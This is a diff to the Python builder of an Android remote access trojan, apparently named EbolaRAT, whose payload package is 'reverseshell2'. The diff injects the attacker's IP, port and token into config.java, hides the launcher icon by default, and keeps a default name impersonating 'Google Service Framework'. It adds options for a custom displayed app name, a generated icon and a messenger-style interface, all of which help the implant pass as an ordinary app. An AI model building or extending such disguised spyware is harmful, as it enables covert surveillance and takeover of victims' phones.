@@ -14,6 +14,7 @@ from subprocess import PIPE, run
 import subprocess
 import shutil
 import socket
+import tempfile
 import threading
 import itertools
 import queue
@@ -363,8 +364,44 @@ def _escape_java_string(value):
     return str(value).replace("\\", "\\\\").replace('"', '\\"')
 
 
-def _patch_config_java(config_path, ip, port, icon, token=None):
-    """Met a jour IP/port/icon (et TOKEN si fourni) dans config.java."""
+def _escape_android_string(value):
+    """Echappe un nom pour un <string> Android (apostrophes, XML, @/?)."""
+    text = " ".join(str(value).replace("\r", " ").replace("\n", " ").split())
+    if not text:
+        raise ValueError("nom d'application vide")
+    text = (text.replace("\\", "\\\\")
+                .replace("'", "\\'")
+                .replace('"', '\\"')
+                .replace("&", "&amp;")
+                .replace("<", "&lt;")
+                .replace(">", "&gt;"))
+    if text[0] in ("@", "?"):
+        text = "\\" + text
+    return text
+
+
+def _patch_strings_xml(strings_path, app_name):
+    """Remplace le nom affiche de l'application dans strings.xml."""
+    with open(strings_path, "r", encoding="utf-8") as f:
+        src = f.read()
+    escaped = _escape_android_string(app_name)
+    # Le nom par defaut est encore cite dans le texte d'aide d'accessibilite.
+    # On remplace d'abord ces occurrences, puis la balise app_name : ainsi un
+    # nom contenant lui-meme "Google Service Framework" n'est pas duplique.
+    new_src = src.replace("Google Service Framework", escaped)
+    new_src, n_app = re.subn(r'(<string\s+name="app_name">).*?(</string>)',
+                             lambda m: m.group(1) + escaped + m.group(2),
+                             new_src, count=1, flags=re.S)
+    if n_app != 1:
+        raise RuntimeError(f"strings.xml: app_name introuvable ({n_app})")
+    with open(strings_path, "w", encoding="utf-8", newline="") as f:
+        f.write(new_src)
+
+
+def _patch_config_java(config_path, ip, port, icon, token=None, ui=None):
+    """Met a jour IP/port/icon/TOKEN/UI dans config.java."""
+    if ui not in (None, "classic", "messenger"):
+        raise ValueError(f"UI inconnue: {ui}")
     with open(config_path, "r", encoding="utf-8") as f:
         src = f.read()
     new_src, n_ip = re.subn(r'(public\s+static\s+String\s+IP\s*=\s*)"[^"]*"',
@@ -375,14 +412,50 @@ def _patch_config_java(config_path, ip, port, icon, token=None):
     # L'option CLI --icon signifie au contraire "icone visible" (defaut = masquee).
     new_src, n_icon = re.subn(r'(public\s+static\s+boolean\s+icon\s*=\s*)(true|false)',
                               lambda m: m.group(1) + ("false" if icon else "true"), new_src, count=1)
+    new_src, n_mess = re.subn(r'(public\s+static\s+boolean\s+MESSENGER\s*=\s*)(true|false)',
+                              lambda m: m.group(1) + ("true" if ui == "messenger" else "false"),
+                              new_src, count=1)
     n_tok = 0
     if token is not None:
         new_src, n_tok = re.subn(r'(public\s+static\s+String\s+TOKEN\s*=\s*)"[^"]*"',
                                  lambda m: m.group(1) + '"' + _escape_java_string(token) + '"', new_src, count=1)
-    if n_ip != 1 or n_port != 1 or n_icon != 1 or (token is not None and n_tok != 1):
-        raise RuntimeError(f"config.java: champs introuvables (IP={n_ip}, port={n_port}, icon={n_icon}, TOKEN={n_tok})")
+    if (n_ip != 1 or n_port != 1 or n_icon != 1 or n_mess != 1
+            or (token is not None and n_tok != 1)):
+        raise RuntimeError(
+            f"config.java: champs introuvables (IP={n_ip}, port={n_port}, icon={n_icon}, "
+            f"MESSENGER={n_mess}, TOKEN={n_tok})")
     with open(config_path, "w", encoding="utf-8") as f:
         f.write(new_src)
+
+
+def _run_icon_generator(icon_path, res_dir):
+    """Genere les mipmaps + icones adaptatives via tools/IconGenerator.java (JDK)."""
+    script = os.path.join(_project_root(), "tools", "IconGenerator.java")
+    if not os.path.isfile(script):
+        print(stdOutput("error") + "\033[1mtools/IconGenerator.java introuvable\033[0m")
+        return False
+    java = shutil.which("java")
+    if not java:
+        print(stdOutput("error") + "\033[1mJava introuvable : JDK 17 requis pour generer l'icone "
+              "et compiler l'APK\033[0m")
+        return False
+    cmd = [java, "-Djava.awt.headless=true", script,
+           os.path.abspath(icon_path), os.path.abspath(res_dir)]
+    try:
+        proc = subprocess.run(cmd, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                              text=True, encoding="utf-8", errors="replace")
+    except Exception as e:
+        print(stdOutput("error") + f"\033[1mEchec generation icone: {e}\033[0m")
+        return False
+    out = (proc.stdout or "").strip()
+    if out:
+        print(stdOutput("info") + "\033[0m\033[1m" + out + "\033[0m")
+    if proc.returncode != 0:
+        err = (proc.stderr or out or "").strip()
+        print(stdOutput("error") + "\033[1mGeneration icone impossible"
+              + (": " + err if err else "") + "\033[0m")
+        return False
+    return True
 
 
 def _find_android_sdk():
@@ -400,7 +473,8 @@ def _find_android_sdk():
     return None
 
 
-def _build_with_gradle(ip, port, output, icon=None, token=None):
+def _build_with_gradle(ip, port, output, icon=None, token=None,
+                       app_name=None, app_icon=None, ui=None):
     """Compile Android_Code avec Gradle (aucun Compiled_apk requis)."""
     root = _project_root()
     android_dir = os.path.join(root, "Android_Code")
@@ -409,14 +483,53 @@ def _build_with_gradle(ip, port, output, icon=None, token=None):
     if not os.path.isfile(config_path):
         print(stdOutput("error") + "\033[1mAndroid_Code introuvable: " + config_path + "\033[0m")
         return False
+    if ui not in (None, "classic", "messenger"):
+        print(stdOutput("error") + f"\033[1mUI inconnue: {ui} (classic ou messenger)\033[0m")
+        return False
+    if app_name is not None and not str(app_name).strip():
+        print(stdOutput("error") + "\033[1m--app-name ne peut pas etre vide\033[0m")
+        return False
+    if app_icon is not None and not os.path.isfile(app_icon):
+        print(stdOutput("error") + "\033[1mIcone introuvable: " + str(app_icon) + "\033[0m")
+        return False
 
-    with open(config_path, "r", encoding="utf-8") as f:
-        original_config = f.read()
+    res_dir = os.path.join(android_dir, "app", "src", "main", "res")
+    strings_path = os.path.join(res_dir, "values", "strings.xml")
+    if not os.path.isdir(res_dir) or not os.path.isfile(strings_path):
+        print(stdOutput("error") + "\033[1mRessources Android introuvables: " + res_dir + "\033[0m")
+        return False
+
+    with open(config_path, "rb") as f:
+        original_config_bytes = f.read()
+
+    # Sauvegarde complete de res/ (nom, icone, strings.xml) pour restauration
+    # systematique apres le build, meme en cas d'erreur.
+    backup_root = tempfile.mkdtemp(prefix="ebolarat_build_")
+    backup_config = os.path.join(backup_root, "config.java")
+    backup_res = os.path.join(backup_root, "res")
+    try:
+        with open(backup_config, "wb") as f:
+            f.write(original_config_bytes)
+        shutil.copytree(res_dir, backup_res)
+    except Exception as e:
+        shutil.rmtree(backup_root, ignore_errors=True)
+        print(stdOutput("error") + f"\033[1mSauvegarde des ressources impossible: {e}\033[0m")
+        return False
 
     local_props_path = os.path.join(android_dir, "local.properties")
     created_local_props = False
     try:
-        _patch_config_java(config_path, ip, port, icon, token)
+        # En mode messagerie, l'icone doit rester visible dans le lanceur.
+        visible_icon = True if icon else (ui == "messenger")
+        _patch_config_java(config_path, ip, port, visible_icon, token, ui=ui)
+        if app_name is not None:
+            _patch_strings_xml(strings_path, app_name)
+            print(stdOutput("info") + "\033[0m\033[1mNom de l'application: "
+                  + str(app_name).strip() + "\033[0m")
+        if app_icon is not None:
+            print(stdOutput("info") + "\033[0m\033[1mGeneration de l'icone personnalisee...\033[0m")
+            if not _run_icon_generator(app_icon, res_dir):
+                return False
         env = os.environ.copy()
         sdk = _find_android_sdk()
         if sdk:
@@ -469,12 +582,22 @@ def _build_with_gradle(ip, port, output, icon=None, token=None):
               + out_path + "\033[0m")
         return True
     finally:
-        # Restaure config.java pour ne pas laisser le depot modifie
+        # Restaure config.java a l'identique (octets d'origine) pour ne pas
+        # laisser le depot modifie.
         try:
-            with open(config_path, "w", encoding="utf-8") as f:
-                f.write(original_config)
+            with open(config_path, "wb") as f:
+                f.write(original_config_bytes)
         except Exception:
             pass
+        # Restaure toutes les ressources (strings.xml, icones, drawables)
+        try:
+            if os.path.isdir(res_dir):
+                shutil.rmtree(res_dir)
+            shutil.copytree(backup_res, res_dir)
+            shutil.rmtree(backup_root, ignore_errors=True)
+        except Exception as restore_err:
+            print(stdOutput("error") + "\033[1mRestauration des ressources impossible: "
+                  + str(restore_err) + ". Sauvegarde conservee dans " + backup_root + "\033[0m")
         if created_local_props:
             try:
                 os.remove(local_props_path)
@@ -534,20 +657,28 @@ def _build_with_compiled_apk(ip, port, output, icon=None):
         return False
 
 
-def build(ip, port, output, icon=None, token=None):
+def build(ip, port, output, icon=None, token=None,
+          app_name=None, app_icon=None, ui=None):
     """Construit l'APK configure avec IP/port.
 
-    - Si Compiled_apk/smali/.../config.smali existe : ancienne methode apktool.
+    - Si Compiled_apk/smali/.../config.smali existe : ancienne methode apktool
+      (options --app-name/--app-icon/--ui non supportees).
     - Sinon : compilation directe du projet Android_Code avec Gradle
-      (IP/port/icon/token injectes dans config.java, restaure ensuite).
+      (IP/port/icon/token/UI dans config.java, nom dans strings.xml, icone
+      generee dans res/, le tout restaure ensuite).
     """
     smali_config = os.path.join(_project_root(), "Compiled_apk", "smali", "com", "example",
                                 "reverseshell2", "config.smali")
     if os.path.isfile(smali_config):
+        if app_name is not None or app_icon is not None or (ui and ui != "classic"):
+            print(stdOutput("error") + "\033[1m--app-name, --app-icon et --ui necessitent "
+                  "le build Gradle (Compiled_apk present : methode apktool incompatible)\033[0m")
+            return False
         ok = _build_with_compiled_apk(ip, port, output, icon=icon)
     else:
         print(stdOutput("info") + "\033[0m\033[1mCompiled_apk absent : compilation via Android_Code/Gradle\033[0m")
-        ok = _build_with_gradle(ip, port, output, icon=icon, token=token)
+        ok = _build_with_gradle(ip, port, output, icon=icon, token=token,
+                                app_name=app_name, app_icon=app_icon, ui=ui)
     if not ok:
         return False
     print(" ")
